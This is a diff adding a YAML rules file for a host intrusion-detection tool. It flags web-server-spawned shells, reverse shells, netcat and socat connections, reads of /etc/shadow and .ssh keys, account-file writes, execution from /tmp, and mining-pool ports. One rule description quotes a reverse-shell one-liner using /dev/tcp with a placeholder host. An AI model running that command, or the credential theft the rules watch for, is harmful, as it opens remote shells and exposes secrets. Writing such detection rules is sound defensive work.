@@ -1,0 +1,89 @@
+# ironsight detection rules. Edited files are reloaded automatically (checked every 2 s);
+# if an edit is invalid, the error is logged and the previous rules stay active.
+#
+# A rule fires when the event type matches and EVERY condition in `match` holds.
+# Operators (each takes a list, numbers/booleans compared as text):
+#   in          some value equals some item       not_in   no value equals any item
+#   starts_with some value starts with some item  contains some value contains some item
+# Fields:
+#   process.name process.exe process.cmdline process.user process.uid process.container_id
+#   parent.name parent.exe
+#   ancestors.name ancestors.exe   (true if ANY ancestor matches)
+#   file.path file.write           (open events only)
+#   net.daddr net.dport net.established   (connect events only)
+# Note: process names are the kernel's 15-character `comm`.
+
+- name: shell_spawned_by_web_server
+  description: A web server started a shell. Typical of a web shell or remote code execution.
+  severity: high
+  event: exec
+  match:
+    - field: process.name
+      in: [sh, bash, dash, zsh, ksh, ash]
+    - field: parent.name
+      in: [nginx, apache2, httpd, node, php-fpm]
+
+- name: reverse_shell
+  description: A shell made an outbound network connection, as in `bash -i >& /dev/tcp/HOST/PORT 0>&1`.
+  severity: critical
+  event: connect
+  match:
+    - field: process.name
+      in: [sh, bash, dash, zsh, ksh, ash]
+
+- name: netcat_connection
+  description: A netcat-style tool made an outbound connection, often used for reverse shells and data exfiltration.
+  severity: high
+  event: connect
+  match:
+    - field: process.name
+      in: [nc, ncat, netcat, socat]
+
+- name: shadow_file_read
+  description: A process other than the usual login and account tools opened the password hash file.
+  severity: high
+  event: open
+  match:
+    - field: file.path
+      starts_with: [/etc/shadow, /etc/gshadow]
+    - field: process.name
+      not_in: [sshd, sudo, su, login, passwd, unix_chkpwd, chage, useradd, usermod, userdel,
+               groupadd, groupmod, gpasswd, chpasswd, systemd-logind, polkitd, cron]
+
+- name: account_file_modified
+  description: A user, password or sudo file was opened for writing outside the usual admin tools.
+  severity: high
+  event: open
+  match:
+    - field: file.path
+      starts_with: [/etc/passwd, /etc/shadow, /etc/sudoers]
+    - field: file.write
+      in: [true]
+    - field: process.name
+      not_in: [passwd, useradd, usermod, userdel, chpasswd, vipw, visudo, chage, groupadd, groupmod]
+
+- name: ssh_key_access
+  description: An unexpected process opened a file inside an .ssh directory (keys, authorized_keys).
+  severity: medium
+  event: open
+  match:
+    - field: file.path
+      contains: [/.ssh/]
+    - field: process.name
+      not_in: [ssh, sshd, ssh-agent, ssh-add, ssh-keygen, scp, sftp-server, git]
+
+- name: exec_from_tmp
+  description: A program ran from a world-writable temp directory, where dropped malware often lives.
+  severity: medium
+  event: exec
+  match:
+    - field: process.exe
+      starts_with: [/tmp/, /var/tmp/, /dev/shm/]
+
+- name: crypto_miner_port
+  description: Outbound connection to a port commonly used by cryptocurrency mining pools (stratum).
+  severity: medium
+  event: connect
+  match:
+    - field: net.dport
+      in: [3333, 3334, 3357, 4444, 5555, 7777, 14433, 14444, 45560, 45700]
